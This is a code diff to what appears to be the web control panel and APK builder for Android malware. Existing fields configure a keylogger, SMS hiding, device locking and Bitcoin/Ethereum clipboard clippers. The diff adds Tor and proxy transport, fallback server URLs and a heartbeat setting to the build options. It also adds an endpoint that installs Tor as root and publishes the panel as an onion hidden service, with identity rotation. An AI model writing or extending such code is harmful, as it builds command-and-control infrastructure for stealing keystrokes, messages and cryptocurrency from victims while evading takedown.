@@ -85,6 +85,9 @@ _RE_USERNAME = re.compile(r'^[A-Za-z0-9_.\-]{1,64}$')
 _BOOL_VALUES = frozenset({'', 'on', 'true', 'false', '1', '0'})
 _APPCRT_VALUES = frozenset({'', '4333', '4340', '4350', '4360', '4370', '4380'})
 _SDKMMM_VALUES = frozenset({'', '858822', '343534', '549539'})
+_TRANSPORT_MODES = frozenset({'', 'normal', 'tor'})
+_RE_HOST = re.compile(r'^[A-Za-z0-9.\-:\[\]]{0,253}$')
+_RE_DIGITS = re.compile(r'^[0-9]{0,5}$')
 
 
 def _flag_values(*extra):
@@ -133,6 +136,12 @@ BUILD_PARAM_SCHEMA = {
     'cryptapk': _flag_values('162'),
     'appcrt': _APPCRT_VALUES,
     'sdkmmm': _SDKMMM_VALUES,
+    'transportmode': _TRANSPORT_MODES,
+    'proxyhost': _RE_HOST,
+    'proxyport': _RE_DIGITS,
+    'heartbeatsec': _RE_DIGITS,
+    'autosync': _flag_values(),
+    'fallbackurls': lambda v: v == '' or all(_RE_SERVER.match(part.strip()) is not None and not any(c in part for c in ('$', '`', '|', '&', '\n', '\r', '\\')) for part in v.split(';') if part.strip()),
     **_COMMON_OBF_FLAGS,
 }
 
@@ -372,7 +381,7 @@ def _run_isolated_job(script_name, validated_args, staged_files):
 
                 subprocess.run(
                     [
-                        'wsl', '-d', 'Ubuntu-24.04', '-u', 'root', '--', 'sh', '-c',
+                        'wsl', '-d', 'Ubuntu-24.04', '-u', 'root', '-e', 'sh', '-c',
                         (
                             f'mkdir -p {wsl_tmp_dir} {wsl_gradle_home}/caches/modules-2 && '
                             f'if [ -d /root/.gradle/wrapper ]; then ln -sfn /root/.gradle/wrapper {wsl_gradle_home}/wrapper; fi && '
@@ -774,7 +783,7 @@ def api_endpoint_config():
     if btc and not _RE_BTC_ADDR.match(btc):
         abort(400, description="Invalid BTC clipper address")
     payload = {'aes_key': aes_key, 'aes_iv': aes_iv}
-    for field in ('policy_push', 'lockDevice', 'offSound', 'keylogger', 'hideSMS', 'clearPush', 'readPush', 'clipperEth', 'clipperBtc', 'clipperEnabled', 'arrayUrl'):
+    for field in ('policy_push', 'lockDevice', 'offSound', 'keylogger', 'hideSMS', 'clearPush', 'readPush', 'clipperEth', 'clipperBtc', 'clipperEnabled', 'transportMode', 'proxyHost', 'proxyPort', 'heartbeatSec', 'autoSync', 'arrayUrl'):
         if field in body:
             payload[field] = body[field]
     try:
@@ -782,6 +791,87 @@ def api_endpoint_config():
         return jsonify(data), code
     except Exception as exc:
         return jsonify({'error': f'Endpoint unreachable: {exc}'}), 503
+
+
+def _tor_status():
+    cmd = (
+        "if [ -s /var/lib/mirage-tor/tor.pid ] && kill -0 \"$(cat /var/lib/mirage-tor/tor.pid)\" 2>/dev/null; "
+        "then echo RUNNING; else echo STOPPED; fi; "
+        "cat /var/lib/mirage-tor/hs/hostname 2>/dev/null || true"
+    )
+    try:
+        res = subprocess.run(
+            ['wsl', '-d', 'Ubuntu-24.04', '-u', 'root', '-e', 'bash', '-c', cmd],
+            cwd=BASE_DIR,
+            capture_output=True,
+            text=True,
+            timeout=10,
+        )
+        lines = [ln.strip() for ln in (res.stdout or '').splitlines() if ln.strip()]
+        running = bool(lines and lines[0] == 'RUNNING')
+        onion = lines[1] if len(lines) > 1 and lines[1].endswith('.onion') else ''
+        return {
+            'available': os.path.isdir(CONFIG['WSL_HTML_DIR']),
+            'running': running,
+            'socks_port': 9050,
+            'hidden_port': 80,
+            'target_port': 8443,
+            'onion_hostname': onion,
+            'onion_url': f'http://{onion}:80' if onion else '',
+        }
+    except Exception as exc:
+        return {'available': False, 'running': False, 'error': str(exc), 'onion_hostname': '', 'onion_url': ''}
+
+
+@app.route('/api/endpoint/tor', methods=['GET', 'POST'])
+@login_required
+def api_endpoint_tor():
+    if request.method == 'GET':
+        return jsonify(_tor_status())
+    if not session.get('is_admin'):
+        abort(403, description="Administrator privileges required")
+    body = request.get_json(silent=True) or {}
+    action = str(body.get('action', '')).strip()
+    if action not in ('start', 'stop', 'new_identity'):
+        abort(400, description="Invalid Tor action")
+    if action == 'stop':
+        subprocess.run(
+            [
+                'wsl', '-d', 'Ubuntu-24.04', '-u', 'root', '-e', 'bash', '-c',
+                "if [ -s /var/lib/mirage-tor/tor.pid ]; then kill \"$(cat /var/lib/mirage-tor/tor.pid)\" 2>/dev/null || true; rm -f /var/lib/mirage-tor/tor.pid; fi",
+            ],
+            cwd=BASE_DIR,
+            capture_output=True,
+            text=True,
+            timeout=10,
+        )
+        time.sleep(0.3)
+        return jsonify({'ok': True, **_tor_status()})
+
+    rotate_clause = "rm -rf /var/lib/mirage-tor/hs/* && " if action == 'new_identity' else ""
+    tor_cmd = (
+        "command -v tor >/dev/null 2>&1 || (apt-get update && DEBIAN_FRONTEND=noninteractive apt-get install -y tor); "
+        "if [ -s /var/lib/mirage-tor/tor.pid ]; then kill \"$(cat /var/lib/mirage-tor/tor.pid)\" 2>/dev/null || true; rm -f /var/lib/mirage-tor/tor.pid; sleep 0.2; fi; "
+        f"mkdir -p /etc/tor /var/lib/mirage-tor/data /var/lib/mirage-tor/hs && {rotate_clause}"
+        "chmod 700 /var/lib/mirage-tor /var/lib/mirage-tor/data /var/lib/mirage-tor/hs && "
+        "SOCKS_LINE='SocksPort 127.0.0.1:9050'; "
+        "if ss -lnt 2>/dev/null | grep -q '127\\.0\\.0\\.1:9050\\b'; then SOCKS_LINE='SocksPort 0'; fi; "
+        "printf '%s\\nPidFile /var/lib/mirage-tor/tor.pid\\nDataDirectory /var/lib/mirage-tor/data\\nHiddenServiceDir /var/lib/mirage-tor/hs\\nHiddenServicePort 80 127.0.0.1:8443\\n' \"$SOCKS_LINE\" > /etc/tor/mirage_torrc && "
+        "tor -f /etc/tor/mirage_torrc --RunAsDaemon 1 && "
+        "for i in $(seq 1 20); do [ -s /var/lib/mirage-tor/hs/hostname ] && break; sleep 0.5; done"
+    )
+    res = subprocess.run(
+        ['wsl', '-d', 'Ubuntu-24.04', '-u', 'root', '-e', 'bash', '-c', tor_cmd],
+        cwd=BASE_DIR,
+        capture_output=True,
+        text=True,
+        timeout=60,
+    )
+    st = _tor_status()
+    st['ok'] = (res.returncode == 0 and st.get('running', False))
+    if not st['ok']:
+        st['error'] = (res.stderr or res.stdout or 'Failed to start Tor daemon').strip()[-300:]
+    return jsonify(st), (200 if st['ok'] else 500)
 
 
 @app.route('/')
